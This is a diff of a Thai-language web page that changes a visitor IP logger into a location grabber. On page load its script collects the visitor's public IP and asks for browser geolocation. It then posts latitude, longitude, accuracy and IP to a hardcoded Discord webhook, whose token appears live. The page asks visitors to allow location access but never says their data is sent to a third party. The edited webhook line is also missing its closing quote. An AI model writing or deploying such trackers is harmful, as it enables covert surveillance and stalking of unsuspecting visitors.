@@ -2,78 +2,139 @@
 <html lang="th">
 <head>
     <meta charset="UTF-8">
-    <title>Tracking Visitor IP</title>
+    <title>Tracking GPS Location</title>
 </head>
 <body>
 
     <h1>ยินดีต้อนรับสู่เว็บไซต์!</h1>
-    <p>กำลังส่งการแจ้งเตือนไปยัง Discord...</p>
+    <p>
+        โปรด **อนุญาต (Allow)** ให้เว็บไซต์เข้าถึงตำแหน่งที่ตั้งของคุณเมื่อมีป๊อปอัปปรากฏขึ้น
+        <br>
+        (หากไม่ได้รับอนุญาต จะส่งแค่ IP Address ไปแทน)
+    </p>
 
     <script>
         // *** 1. แทนที่ URL นี้ด้วย Discord Webhook URL ของคุณ ***
-        const DISCORD_WEBHOOK_URL = 'https://canary.discord.com/api/webhooks/1425736857316102165/AvPQT108AMeftugXZSqzlMmEngYB_0RVgHvQxAVbK7dX3j8_yFtztiadnrtH8O_8ingj';
-        
-        // ฟังก์ชันสำหรับดึง IP และส่งไปยัง Discord
-        function logVisitorIP() {
-            // ดึง IP Address สาธารณะของผู้ใช้จาก API ภายนอก
+        const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1425736857316102165/AvPQT108AMeftugXZSqzlMmEngYB_0RVgHvQxAVbK7dX3j8_yFtztiadnrtH8O_8ingj;
+
+        // ฟังก์ชันสำหรับส่งข้อมูลไปยัง Discord Webhook
+        function sendToDiscord(title, description, fields, color = 16776960) {
+            const payload = {
+                username: "GPS Location Tracker 🛰️",
+                avatar_url: "https://i.imgur.com/QdG9y0o.png",
+                embeds: [{
+                    title: title,
+                    description: description,
+                    color: color,
+                    fields: fields,
+                    footer: {
+                        text: "แจ้งเตือนจาก Webhook Script"
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload),
+            })
+            .then(response => {
+                if (response.ok) {
+                    console.log('ส่งข้อมูลไปยัง Discord เรียบร้อยแล้ว!');
+                } else {
+                    console.error('การส่งข้อมูลไปยัง Discord ล้มเหลว:', response.statusText);
+                }
+            })
+            .catch(error => {
+                console.error('เกิดข้อผิดพลาดในการส่งข้อมูล:', error);
+            });
+        }
+
+        // 2. ฟังก์ชันหลักในการดึงข้อมูล
+        function logLocation() {
+            // ดึง Public IP (ใช้เป็นข้อมูลสำรอง และข้อมูลเสริม)
             fetch('https://api.ipify.org?format=json')
                 .then(response => response.json())
-                .then(data => {
-                    const userIP = data.ip;
+                .then(ipData => {
+                    const userIP = ipData.ip || 'ไม่พบ IP';
+                    const ipField = { name: "🌐 Public IP", value: `\`${userIP}\``, inline: true };
                     
-                    // สร้างข้อความ (Payload) สำหรับ Discord
-                    const payload = {
-                        username: "Visitor Logger Bot",
-                        avatar_url: "https://i.imgur.com/gK1qO5E.png", // เปลี่ยนรูปไอคอนตามต้องการ
-                        embeds: [{
-                            title: "🚨 มีผู้เข้าชมเว็บไซต์ใหม่! 🚨",
-                            description: `มีคนเข้าชมหน้าเว็บ **${document.title}**`,
-                            color: 16750848, // สีส้ม
-                            fields: [
-                                {
-                                    name: "IP Address",
-                                    value: `\`${userIP}\``,
-                                    inline: true
-                                },
-                                {
-                                    name: "เวลา",
-                                    value: new Date().toLocaleString('th-TH'),
-                                    inline: true
+                    // ตรวจสอบว่าเบราว์เซอร์รองรับ Geolocation API หรือไม่
+                    if ("geolocation" in navigator) {
+                        
+                        // ขอสิทธิ์ในการเข้าถึงพิกัด
+                        navigator.geolocation.getCurrentPosition(
+                            
+                            // *** (A) กรณีผู้ใช้อนุญาต (Success) ***
+                            (position) => {
+                                const lat = position.coords.latitude;
+                                const lon = position.coords.longitude;
+                                const accuracy = position.coords.accuracy;
+
+                                const fields = [
+                                    { name: "✅ สถานะ", value: "**ได้รับอนุญาต (GPS Real)**", inline: false },
+                                    { name: "🗺️ ละติจูด (Latitude)", value: `\`${lat}\``, inline: true },
+                                    { name: "🗺️ ลองจิจูด (Longitude)", value: `\`${lon}\``, inline: true },
+                                    { name: "แม่นยำประมาณ", value: `${accuracy} เมตร`, inline: false },
+                                    ipField
+                                ];
+                                sendToDiscord(
+                                    "🟢 เข้าชมเว็บไซต์ใหม่ - ได้รับพิกัด GPS",
+                                    `พิกัดจริงของผู้เข้าชมหน้าเว็บ **${document.title}**`,
+                                    fields, 
+                                    3447003 // สีฟ้า
+                                );
+                            },
+
+                            // *** (B) กรณีผู้ใช้ปฏิเสธ/เกิดข้อผิดพลาด (Error) ***
+                            (error) => {
+                                let errorMsg = 'ผู้ใช้ปฏิเสธการเข้าถึงตำแหน่งที่ตั้ง';
+                                if (error.code === error.PERMISSION_DENIED) {
+                                    errorMsg = 'ผู้ใช้ปฏิเสธการเข้าถึงตำแหน่งที่ตั้ง';
+                                } else if (error.code === error.POSITION_UNAVAILABLE) {
+                                    errorMsg = 'ไม่สามารถระบุตำแหน่งที่ตั้งได้';
                                 }
-                            ],
-                            footer: {
-                                text: "แจ้งเตือนจาก Webhook Script"
+                                
+                                const fields = [
+                                    { name: "❌ สถานะ", value: `**ปฏิเสธ/ข้อผิดพลาด**: ${errorMsg}`, inline: false },
+                                    ipField
+                                ];
+                                sendToDiscord(
+                                    "🟠 เข้าชมเว็บไซต์ใหม่ - **ปฏิเสธพิกัด**",
+                                    `ไม่สามารถดึงพิกัด GPS ได้ (ส่งแค่ IP)`,
+                                    fields,
+                                    16741930 // สีส้ม
+                                );
+                            },
+                            {
+                                enableHighAccuracy: false, // ใช้พิกัดที่ไม่ต้องแม่นยำสูงมาก (เพื่อความรวดเร็ว)
+                                timeout: 5000 // เวลารอสูงสุด 5 วินาที
                             }
-                        }]
-                    };
-
-                    // ส่งข้อมูลไปยัง Discord Webhook
-                    fetch(DISCORD_WEBHOOK_URL, {
-                        method: 'POST',
-                        headers: {
-                            'Content-Type': 'application/json',
-                        },
-                        body: JSON.stringify(payload),
-                    })
-                    .then(response => {
-                        if (response.ok) {
-                            console.log('ส่งข้อมูลไปยัง Discord เรียบร้อยแล้ว!');
-                        } else {
-                            console.error('การส่งข้อมูลไปยัง Discord ล้มเหลว:', response.statusText);
-                        }
-                    })
-                    .catch(error => {
-                        console.error('เกิดข้อผิดพลาดในการส่งข้อมูล:', error);
-                    });
-
+                        );
+                    } else {
+                        // (C) กรณีเบราว์เซอร์ไม่รองรับ
+                        const fields = [
+                            { name: "⚠️ สถานะ", value: "**เบราว์เซอร์ไม่รองรับ Geolocation**", inline: false },
+                            ipField
+                        ];
+                        sendToDiscord(
+                            "🔴 เข้าชมเว็บไซต์ใหม่ - ไม่รองรับ Geolocation",
+                            `เบราว์เซอร์ไม่รองรับการดึงพิกัด GPS (ส่งแค่ IP)`,
+                            fields,
+                            15105570 // สีแดง
+                        );
+                    }
                 })
                 .catch(error => {
-                    console.error('ไม่สามารถดึง IP Address ได้:', error);
+                    console.error('ไม่สามารถดึง IP Public ได้:', error);
                 });
         }
 
         // เรียกใช้งานฟังก์ชันทันทีที่โหลดหน้าเว็บเสร็จ
-        logVisitorIP();
+        logLocation();
     </script>
 </body>
 </html>
